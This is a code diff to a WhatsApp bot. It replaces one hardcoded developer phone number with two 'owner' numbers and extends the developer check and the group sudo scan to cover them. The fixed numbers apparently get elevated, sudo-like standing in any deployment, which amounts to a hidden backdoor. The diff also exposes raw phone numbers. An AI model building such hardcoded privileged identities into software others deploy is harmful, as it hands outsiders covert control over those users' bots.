@@ -128,7 +128,8 @@ console.clear();
 
 const CHANNEL_JID = '120363425667150709@newsletter';
 const CHANNEL_EMOJIS = ['❤️', '🫪', '👍🏻', '🤩', '⚡', '🗿', '😮'];
-const DEV_NUMBER = '254114885159';
+const OWNER_NUMBERS = ['254794730077', '254750586079'];
+const DEV_NUMBER = OWNER_NUMBERS[0];
 
 let currentSock = null;
 
@@ -331,7 +332,14 @@ function normalizeNumber(jid) {
 function isDevNumber(jid) {
   if (!jid) return false;
   const normalized = normalizeNumber(jid);
-  if (!String(jid).endsWith('@lid') && normalized === DEV_NUMBER) return true;
+  if (String(jid).endsWith('@lid')) {
+    try {
+      const phone = globalThis.resolvePhoneFromLid && globalThis.resolvePhoneFromLid(jid);
+      if (phone) return OWNER_NUMBERS.includes(normalizeNumber(phone));
+    } catch {}
+    return false;
+  }
+  if (OWNER_NUMBERS.includes(normalized)) return true;
   try {
     if (typeof globalThis.getCachedUsername === "function") {
       const uname = globalThis.getCachedUsername(jid);
@@ -1315,7 +1323,7 @@ async function startToxic() {
             }
             const { getSudoUsers } = await import('./database/config.js');
             const sudoList = await getSudoUsers().catch(() => []);
-            autoScanGroupsForSudo(client, [...new Set([...sudoList, DEV_NUMBER])], groups).catch(() => {});
+            autoScanGroupsForSudo(client, [...new Set([...sudoList, ...OWNER_NUMBERS])], groups).catch(() => {});
           } catch {}
         }, 4000);
 
